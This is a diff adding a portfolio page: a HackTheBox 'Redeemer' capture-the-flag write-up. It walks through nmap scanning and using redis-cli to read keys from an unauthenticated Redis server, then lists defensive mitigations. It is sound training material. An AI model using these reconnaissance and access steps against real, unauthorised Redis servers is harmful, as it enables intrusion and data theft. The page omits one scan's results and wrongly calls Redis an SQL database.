@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Redeemer">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Very Easy">
+    <meta name="machine-date" content="2025-07-26">
+    <meta name="machine-tags" content="nmap, redis, redis-cli, unauthenticated">
+    <meta name="machine-description" content="Starting Point Tier 0. A Redis server hidden from the default scan, open to anyone with redis-cli.">
+    <title>exo-exe // Redeemer</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Redeemer</h1>
+                    <p class="post-subtitle">An unauthenticated Redis database on a non-standard scan</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 26th July 2025</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-veryeasy">Very Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, redis, redis-cli, unauthenticated</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>The default top-1000 scan found nothing, so a full port scan was needed to find Redis on 6379. The instance had no authentication, so <code>redis-cli</code> could list the keys and read the flag.</p>
+                    <h2>Enumeration</h2>
+                    <p>We can use NMAP to scan the network:</p>
+                    <pre><code>nmap -sV 10.129.136.187
+</code></pre>
+                    <p>Using -sV will get the version of the software running on the port if possible. This is useful for initial access.</p>
+                    <p>Using -p- will typically take longer to scan as it does all ports and not just the most common ones.</p>
+                    <p>Network Scan Results:</p>
+                    <pre><code>Starting Nmap 7.95 ( https://nmap.org ) at 2025-07-26 17:37 BST
+Nmap scan report for 10.129.136.187
+Host is up (0.099s latency).
+All 1000 scanned ports on 10.129.136.187 are in ignored states.
+Not shown: 795 closed tcp ports (reset), 205 filtered tcp ports (no-response)
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 3.06 seconds
+</code></pre>
+                    <p>So we can see that there was no results from the scan. Meaning the service is more than likely running on a different port or the network is stopping our scans. We can try a couple of different techniques for this.</p>
+                    <pre><code>nmap -sV -p- 10.129.136.187
+</code></pre>
+                    <p>Network Scan Results: </p>
+                    <h2>Foothold</h2>
+                    <p>To target Redis, we need to install the correct tools using:</p>
+                    <pre><code>sudo apt install redis-tools
+</code></pre>
+                    <p>To show what settings we need to alter we can enter the following:</p>
+                    <pre><code>redis-cli --help
+redis-cli 8.0.2
+
+Usage: redis-cli [OPTIONS] [cmd [arg [arg ...]]]
+  -h &lt;hostname&gt;      Server hostname (default: 127.0.0.1).
+  -p &lt;port&gt;          Server port (default: 6379).
+  -t &lt;timeout&gt;       Server connection timeout in seconds (decimals allowed).
+                     Default timeout is 0, meaning no limit, depending on the OS.
+  -s &lt;socket&gt;        Server socket (overrides hostname and port).
+  -a &lt;password&gt;      Password to use when connecting to the server.
+                     You can also use the REDISCLI_AUTH environment
+                     variable to pass this password more safely
+                     (if both are used, this argument takes precedence).
+  --user &lt;username&gt;  Used to send ACL style 'AUTH username pass'. Needs -a.
+[... 121 lines trimmed ...]
+
+When no command is given, redis-cli starts in interactive mode.
+Type &quot;help&quot; in interactive mode for information on available commands
+and settings.
+</code></pre>
+                    <p>We can use the -h argument to target our specific server hostname:</p>
+                    <pre><code>redis-cli -h 10.129.136.187
+</code></pre>
+                    <p>We can use the info command to see what the server is doing:</p>
+                    <pre><code>10.129.136.187:6379&gt; info
+# Server
+redis_version:5.0.7
+redis_git_sha1:00000000
+redis_git_dirty:0
+redis_build_id:66bd629f924ac924
+redis_mode:standalone
+os:Linux 5.4.0-77-generic x86_64
+arch_bits:64
+multiplexing_api:epoll
+atomicvar_api:atomic-builtin
+gcc_version:9.3.0
+process_id:753
+run_id:d5d940007afc188fdf9e8809a45ba3a997c5c088
+[... 122 lines trimmed ...]
+cluster_enabled:0
+
+# Keyspace
+db0:keys=4,expires=0,avg_ttl=0
+</code></pre>
+                    <p>In the "Keyspace" section noted in the info command we can see a database 0. We can see this using:</p>
+                    <pre><code>10.129.136.187:6379&gt; select 0
+OK
+</code></pre>
+                    <p>and then list all of the keys in it by entering:</p>
+                    <pre><code>10.129.136.187:6379&gt; keys *
+1) &quot;flag&quot;
+2) &quot;stor&quot;
+3) &quot;temp&quot;
+4) &quot;numb&quot;
+</code></pre>
+                    <p>Again if we simply use the get command we will collect the flag and complete the machine:</p>
+                    <pre><code>10.129.136.187:6379&gt; get flag
+&quot;[flag redacted]&quot;
+</code></pre>
+                    <h2>Flags</h2>
+                    <p>Flag captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>I will forever dislike SQL and its databases but following along with Redis-cli was relatively simple.</p>
+                    <ul>
+                        <li>Enable Redis authentication (<code>requirepass</code> / ACLs) and protected mode.</li>
+                        <li>Bind Redis to localhost or an internal interface and firewall the port.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
